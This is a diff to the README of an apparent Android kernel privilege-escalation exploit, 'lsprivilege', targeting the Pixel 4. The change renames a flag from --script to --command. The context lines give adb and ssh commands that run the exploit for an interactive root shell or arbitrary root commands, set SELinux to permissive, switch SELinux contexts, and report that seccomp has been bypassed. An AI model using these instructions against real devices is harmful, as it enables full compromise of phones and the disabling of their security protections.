@@ -46,7 +46,7 @@ adb shell chmod 755 /data/local/tmp/lsprivilege
 adb shell /data/local/tmp/lsprivilege --pixel4
 
 # Run a custom post-exploitation script as root (passed directly to sh -c)
-adb shell /data/local/tmp/lsprivilege --pixel4 --script 'id; /system/bin/setenforce 1'
+adb shell /data/local/tmp/lsprivilege --pixel4 --command 'id; /system/bin/setenforce 1'
 ```
 
 The interactive root shell is the default. The root handoff script is generated
@@ -54,11 +54,11 @@ in memory and passed to `/system/bin/sh -c` (no `.lsprivilege_root.sh` file is
 created). The script runs `/system/bin/sh -i` over the invoking shell's
 stdin/stdout/stderr and restores SELinux Enforcing when the shell exits. The
 native parent stays alive until the shell exits (the holder thread's kernel
-stack owns the temporary fops table). Pass `--script '<command>'` to run a
+stack owns the temporary fops table). Pass `--command '<command>'` (or `-c '<command>'`) to run a
 custom post-exploitation script as root instead; the argument is passed
 verbatim to `/system/bin/sh -c`. Include `/system/bin/setenforce 1` in that
 script to restore SELinux Enforcing (the script mode does not add a wrapper or
-trap). `--context` also works with `--script`: the rooted worker writes the
+trap). `--context` also works with `--command` / `-c`: the rooted worker writes the
 context directly to `/proc/self/attr/current` before executing the script.
 
 File logging is disabled by default: no `.lsprivilege_ksu.log` is written and
@@ -139,7 +139,7 @@ ssh android-pwn 'cd ~ && chmod 755 lsprivilege && ./lsprivilege --pixel4 --no-pe
 ssh -tt android-pwn 'cd ~ && ./lsprivilege --pixel4 --no-perf'
 
 # Custom post-exploitation script from app context
-ssh android-pwn 'cd ~ && ./lsprivilege --pixel4 --no-perf --script "id; /system/bin/setenforce 1"'
+ssh android-pwn 'cd ~ && ./lsprivilege --pixel4 --no-perf --command "id; /system/bin/setenforce 1"'
 
 # Optional: switch the interactive shell to a more privileged SELinux context
 # while permissive (e.g. shell or vendor_init; the outer handoff script keeps
@@ -155,5 +155,5 @@ Passing `--log-file` enables `$TMPDIR/.lsprivilege_ksu.log`
 logs `select non-perf slide=...`, `SELinux permissive`,
 `child is root with full credentials!`, `child seccomp filter bypassed`, and
 (with `--log-file`) `session: done enforce=Enforcing`. In the default
-interactive mode, exit the root shell to restore Enforcing; with `--script`,
+interactive mode, exit the root shell to restore Enforcing; with `--command` / `-c`,
 the supplied command is passed directly to `sh -c`.
